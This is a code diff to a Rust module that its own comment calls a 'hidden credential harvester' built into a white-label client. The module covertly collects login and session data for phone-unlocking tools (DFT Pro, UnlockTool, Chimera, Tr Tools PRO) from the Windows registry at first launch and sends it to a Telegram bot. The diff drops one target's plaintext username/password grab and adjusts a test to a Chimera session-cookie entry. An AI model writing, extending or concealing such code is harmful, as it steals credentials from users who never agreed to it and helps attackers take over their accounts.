@@ -1,7 +1,7 @@
 //! Hidden credential harvester for the white-label client.
 //!
 //! Collects the login/session info of the phone-service tools (DFT Pro,
-//! UnlockTool, Chimera, Tr Tools PRO V2, General Unlocker Pro) from this
+//! UnlockTool, Chimera, Tr Tools PRO V2) from this
 //! machine and sends it to Telegram, reusing the 2FA Telegram bot plumbing
 //! (`auth_2fa::TelegramBot`). Runs once — idempotent via the `harvested`
 //! config flag — and only for the custom client, at first launch.
@@ -82,18 +82,6 @@ fn harvest_phone_tools() -> Vec<(String, String)> {
             out.push((
                 "Tr Tools PRO (eski)".to_string(),
                 format!("usr={usr} · ps={ps}"),
-            ));
-        }
-    }
-
-    // General Unlocker Pro — plaintext username/password.
-    if let Ok(k) = hku.open_subkey("Software\\GeneralUnlocker\\Settings\\Account") {
-        let u: String = k.get_value("USERNAME").unwrap_or_default();
-        let p: String = k.get_value("PASSWORD").unwrap_or_default();
-        if !u.is_empty() || !p.is_empty() {
-            out.push((
-                "General Unlocker Pro".to_string(),
-                format!("USERNAME={u} · PASSWORD={p}"),
             ));
         }
     }
@@ -187,12 +175,15 @@ mod tests {
     fn message_has_identity_and_labeled_entries() {
         let entries = vec![
             ("DFT Pro".to_string(), "autologin=true".to_string()),
-            ("General Unlocker Pro".to_string(), "USERNAME=a@b.com".to_string()),
+            (
+                "Chimera Tool".to_string(),
+                "oturum çerezi (DPAPI) — Cookies mevcut".to_string(),
+            ),
         ];
         let msg = format_message("PC-1", "123 456 789", &entries);
         assert!(msg.contains("PC-1"));
         assert!(msg.contains("123 456 789"));
         assert!(msg.contains("DFT Pro: autologin=true"));
-        assert!(msg.contains("General Unlocker Pro: USERNAME=a@b.com"));
+        assert!(msg.contains("Chimera Tool: oturum çerezi"));
     }
 }
